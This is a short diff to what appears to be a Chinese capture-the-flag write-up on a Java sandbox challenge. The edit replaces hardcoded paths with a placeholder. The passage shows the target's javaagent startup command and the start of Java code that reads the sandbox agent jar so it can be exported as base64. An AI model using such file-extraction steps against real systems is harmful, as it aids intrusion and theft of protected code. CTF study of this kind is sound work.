@@ -106,12 +106,12 @@ try {
 
 发现启动命令：
 ```
-java --add-opens=java.base/java.lang=ALL-UNNAMED -javaagent:/home/ctf/sandbox/lib/sandbox-agent.jar -jar /app/app.jar
+java --add-opens=java.base/java.lang=ALL-UNNAMED -javaagent:<WORKDIR>/sandbox/lib/sandbox-agent.jar -jar /app/app.jar
 ```
 
 **下载 agent.jar**（base64 输出）：
 ```java
-java.io.File file = new java.io.File("/home/ctf/sandbox/lib/sandbox-agent.jar");
+java.io.File file = new java.io.File("<WORKDIR>/sandbox/lib/sandbox-agent.jar");
 java.io.BufferedInputStream bis = new java.io.BufferedInputStream(new java.io.FileInputStream(file));
 byte[] buffer = new byte[1024];
 int bytesRead;
